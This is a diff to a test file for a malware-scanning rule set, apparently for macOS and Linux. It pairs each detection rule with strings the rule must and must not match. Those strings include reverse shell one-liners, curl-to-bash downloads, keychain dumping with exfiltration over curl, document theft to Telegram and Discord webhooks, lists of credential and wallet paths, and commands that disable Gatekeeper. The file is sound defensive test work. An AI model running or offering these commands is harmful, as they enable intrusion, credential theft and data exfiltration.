@@ -19,15 +19,15 @@ const CASES = {
   EICAR_Test_File: { yes: [[EICAR, 'e.com']], no: [[EICAR.slice(0, 40), 'e.com'], [`about the test file: ${EICAR}`, 'notes.txt']] },
   Password_Prompt_Phishing: { yes: [[sh('osascript -e \'display ', 'dialog "Password" with hidden ', 'answer\'')], [machO(j('display ', 'dialog "x" with hidden ', 'answer')), 'helper']], no: [[sh('osascript -e \'display ', 'dialog "Build finished"\'')], [sh('read -s -p "Password: " p')]] },
   Download_Piped_To_Shell: { yes: [[sh('curl -fsSL ', X, ' | ', 'bash')], [sh('wget -qO- ', X, ' | sudo ', 'sh')]], no: [[sh('curl -fsSL ', X, ' -o a.tgz')], [sh('curl -s ', X, ' | jq .name')], [sh('curl -s ', X, ' | shasum -a 256')]] },
-  Base64_Decoded_And_Run: { yes: [[sh('echo ZWNobyBoaQ== | base64 ', '-d | sh')], [sh('eval "$(echo ZWNobyBoaQ== | base64 ', '--decode)"')]], no: [[sh('echo "$CERT" | base64 ', '-d > cert.pem')], [sh('base64 logo.png | pbcopy')]] },
-  Reverse_Shell: { yes: [[sh('bash -i >& /dev/', 'tcp/198.51.100.7/4444 0>&1')], [j('import socket,os,pty\ns=socket.', 'socket()\nos.', 'dup2(s.fileno(),0)\npty.', 'spawn("/bin/sh")\n'), 'x.py']], no: [[sh('nc -z localhost 5432')], [j('import socket\ns=socket.', 'socket()\ns.connect(("localhost",80))\n'), 'x.py']] },
-  Security_Protection_Disabled: { yes: [[sh('sudo spctl ', '--master-disable')], [sh('csrutil ', 'disable')]], no: [[sh('spctl --status')], [sh('csrutil status')]] },
+  Base64_Decoded_And_Run: { yes: [[sh('bash -c "$(echo ZWNobyBoaQ== | base64 ', '-d)"')], [sh('echo ZWNobyBoaQ== | base64 ', '-d | sh')], [sh('eval "$(echo ZWNobyBoaQ== | base64 ', '--decode)"')]], no: [[sh('echo "$CERT" | base64 ', '-d > cert.pem')], [sh('base64 logo.png | pbcopy')]] },
+  Reverse_Shell: { yes: [[sh('nc 198.51.100.7 4444 -', 'e /bin/', 'sh')], [sh('nc -', 'e /bin/', 'sh 198.51.100.7 4444')], [sh('bash -i >& /dev/', 'tcp/198.51.100.7/4444 0>&1')], [j('import socket,os,pty\ns=socket.', 'socket()\nos.', 'dup2(s.fileno(),0)\npty.', 'spawn("/bin/sh")\n'), 'x.py']], no: [[sh('nc -z localhost 5432')], [sh('nc 10.0.0.5 80 < request.txt; cat -e /bin/', 'sh')], [j('import socket\ns=socket.', 'socket()\ns.connect(("localhost",80))\n'), 'x.py']] },
+  Security_Protection_Disabled: { yes: [[sh('defaults write com.apple.Launch', 'Services LSQuar', 'antine -bool false')], [sh('sudo spctl ', '--master-disable')], [sh('csrutil ', 'disable')]], no: [[sh('spctl --status')], [sh('csrutil status')]] },
   Quarantine_Flag_Removed: { yes: [[sh('xattr ', '-d com.apple.quarantine Tool.app')], [sh('xattr ', '-cr Tool.app')]], no: [[sh('xattr -l Tool.app')], [sh('xattr -p com.apple.quarantine Tool.app')]] },
   Keychain_Dump: { yes: [[sh('security ', 'dump-keychain -d login.keychain')], [j('import chain', 'breaker\n'), 'x.py']], no: [[sh('security list-keychains')], [sh(KC)]] },
   Keychain_Read_And_Send: { yes: [[sh('P=$(', KC, ')\ncurl ', '-d "$P" ', X)]], no: [[sh('P=$(', KC, ')\n./deploy "$P"')], [sh('curl ', '-d a=1 ', X)]] },
-  Credential_Store_Collector: { yes: [[machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json', 'exodus' + '.wallet'].join('\0')), 'svc']], no: [[machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json'].join('\0')), 'browser-import'], [machO('exodus' + '.wallet'), 'wallet']] },
-  Exfiltration_To_Chat_Bot: { yes: [[sh('zip -r a.zip docs\ncurl -F document=@a.zip ', BOT)], [sh('ditto -c -k docs a.zip\ncurl -F f=@a.zip https://dis', 'cord.com/api/webhooks/1/x')]], no: [[sh('curl -d text=done https://api.tele', 'gram.org/bot1:x/sendMessage')], [sh('zip -r a.zip docs\nscp a.zip backup:')]] },
-  Coin_Miner: { yes: [[machO(j('stra', 'tum+tcp://pool.example:3333')), 'svc'], [elf(j('xm', 'rig --donate', '-level 1')), 'kworkerd']], no: [[machO(j('uses rand', 'omx for proofs')), 'node'], [machO(j('stra', 'tum: tcp:// pools')), 'geology']] },
+  Credential_Store_Collector: { yes: [...['Electrum' + '/wallets', 'nkbihfbeogaea' + 'oehlefnkodbefgpgknn', 'Coin' + 'omi', 'atomic/Local' + ' Storage', 'Telegram Desktop' + '/tdata'].map((w) => [machO(['Web' + ' Data', 'cookies' + '.sqlite', 'key4' + '.db', w].join('\0')), 'svc']), [machO(['login' + '.keychain', 'Web' + ' Data', 'key4' + '.db', 'exodus' + '.wallet'].join('\0')), 'svc'], [machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json', 'exodus' + '.wallet'].join('\0')), 'svc']], no: [[machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json'].join('\0')), 'browser-import'], [machO('exodus' + '.wallet'), 'wallet']] },
+  Exfiltration_To_Chat_Bot: { yes: [[j('import zip', 'file\nzip', 'file.ZipFile("a.zip","w")\npost("', BOT, '")\n'), 'x.py'], [sh('zip -r a.zip docs\ncurl -F document=@a.zip ', BOT)], [sh('ditto -c -k docs a.zip\ncurl -F f=@a.zip https://dis', 'cord.com/api/webhooks/1/x')]], no: [[sh('curl -d text=done https://api.tele', 'gram.org/bot1:x/sendMessage')], [sh('zip -r a.zip docs\nscp a.zip backup:')]] },
+  Coin_Miner: { yes: [[machO(j('stra', 'tum+ssl://pool.example:3333')), 'svc'], [machO(j('stra', 'tum+tls://pool.example:3333')), 'svc'], [elf(j('rand', 'omx --donate', '-level 1')), 'kworkerd'], [machO(j('stra', 'tum+tcp://pool.example:3333')), 'svc'], [elf(j('xm', 'rig --donate', '-level 1')), 'kworkerd']], no: [[machO(j('uses rand', 'omx for proofs')), 'node'], [machO(j('stra', 'tum: tcp:// pools')), 'geology']] },
   Launch_Agent_Planted_By_Download: { yes: [[sh('curl -o a.plist ', X, '\ncp a.plist ~/Library/Launch', 'Agents/\nlaunch', 'ctl load a.plist')]], no: [[sh('cp my.plist ~/Library/Launch', 'Agents/\nlaunch', 'ctl load my.plist')], [sh('curl -o a.plist ', X)]] },
   Admin_Shell_From_AppleScript: { yes: [[j('do shell ', 'script "curl ', X, ' -o /tmp/a" with administrator ', 'privileges'), 'i.applescript']], no: [[j('do shell ', 'script "softwareupdate -l" with administrator ', 'privileges'), 'i.applescript'], [j('do shell ', 'script "curl ', X, '"'), 'i.applescript']] },
   Linux_Preload_Hijack: { yes: [[sh('echo /tmp/x.so >> /etc/ld.so', '.preload')], [sh('echo /tmp/x.so | sudo tee -a /etc/ld.so', '.preload')]], no: [[sh('cat /etc/ld.so', '.preload')], [sh('echo /opt/lib >> /etc/ld.so.conf')]] },
@@ -80,4 +80,13 @@ test('archives it cannot open, and contents it cannot reach, are said', () => {
   assert.strictEqual(partly(Buffer.concat([Buffer.from(sh('exit 0')), z]), 'run.sh'), 'inside', 'a zip behind a script');
   const none = Buffer.from(z); none.writeUInt16LE(0, none.length - 12); assert.ok(found([none, 'a.zip']).includes('EICAR_Test_File'), 'a zip that says it is empty');
   assert.strictEqual(partly(tar([{ name: 's', type: 'S', data: 'x' }]), 'a.tar'), 'inside', 'an entry of a kind it cannot read');
+});
+
+test('every pattern in every rule is used by one of the examples it must find', () => {
+  const Y = require('../lib/scan/yara.js');
+  for (const r of B.rules.rules) {
+    const seen = new Set();
+    for (const [d] of CASES[r.name].yes) for (const h of Y.match(B.rules, Buffer.from(d), { filesize: d.length })) if (h.rule === r.name) for (const x of h.strings) seen.add(x.id);
+    assert.deepStrictEqual([...r.strings.keys()].filter((k) => !seen.has(k)), [], r.name);
+  }
 });
